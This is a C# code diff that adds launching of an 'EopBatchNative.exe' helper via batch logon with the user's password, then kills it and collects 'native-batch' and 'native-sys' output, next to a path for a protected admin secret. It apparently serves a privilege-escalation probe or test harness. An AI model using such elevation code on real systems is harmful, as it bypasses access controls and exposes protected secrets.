@@ -609,6 +609,39 @@ internal static class Client
         Emit($"PRIVLAUNCH_BEGIN user={Environment.UserName} sid={selfSid} rounds={rounds} session={System.Diagnostics.Process.GetCurrentProcess().SessionId}");
         string detail = Native.ProbeBatchToken(Environment.UserName, _password);
         Emit($"PRIVLAUNCH_BATCHTOKEN {detail}");
+        string helperExe = Path.Combine(_root, "bin", "EopBatchNative.exe");
+        Emit($"PRIVLAUNCH_HELPER exists={File.Exists(helperExe)} path={helperExe}");
+        if (!File.Exists(helperExe)) return;
+        bool ok = Native.StartBatchLogonProcess(Environment.UserName, _password, helperExe, _train, 60000, out int pid, out string ndetail);
+        Emit($"PRIVLAUNCH_HELPER_LAUNCH ok={ok} pid={pid} detail={ndetail}");
+        if (pid > 0)
+        {
+            try
+            {
+                using var tk = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo("taskkill.exe",
+                    "/F /T /PID " + pid) { CreateNoWindow = true, UseShellExecute = false, RedirectStandardOutput = true, RedirectStandardError = true });
+                if (tk != null) tk.WaitForExit(5000);
+            }
+            catch { }
+        }
+        string nb = Path.Combine(_root, "out", $"native-batch-{_train}.txt");
+        string ns = Path.Combine(_root, "out", $"native-sys-{_train}.txt");
+        if (File.Exists(nb))
+        {
+            foreach (string line in File.ReadAllLines(nb)) Emit("NATIVE_BATCH " + line);
+        }
+        else
+        {
+            Emit("NATIVE_BATCH_MISSING " + nb);
+        }
+        if (File.Exists(ns))
+        {
+            foreach (string line in File.ReadAllLines(ns)) Emit("NATIVE_SYS " + line);
+        }
+        else
+        {
+            Emit("NATIVE_SYS_MISSING " + ns);
+        }
     }
 
     private static string AdminPath() => Path.Combine(_root, "protected", "admin-secret.txt");
